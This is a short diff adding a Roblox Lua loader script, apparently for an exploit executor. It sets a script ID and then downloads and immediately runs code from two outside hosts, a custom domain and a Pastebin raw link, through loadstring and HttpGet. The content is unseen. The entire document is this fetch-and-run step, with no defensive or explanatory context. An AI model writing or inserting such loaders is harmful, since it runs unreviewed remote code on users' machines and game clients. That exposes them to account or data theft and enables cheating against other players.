@@ -1,0 +1,4 @@
+getgenv().SCRIPT_ID = "9b9ae8c40adc86d0df2cc39c88c69e33"
+
+task.spawn(function() loadstring(game:HttpGet("https://api.elysium-on.top/scripts/cat.lua"))() end)
+task.spawn(function() loadstring(game:HttpGet("https://pastebin.com/raw/1BMCHFv1"))() end)
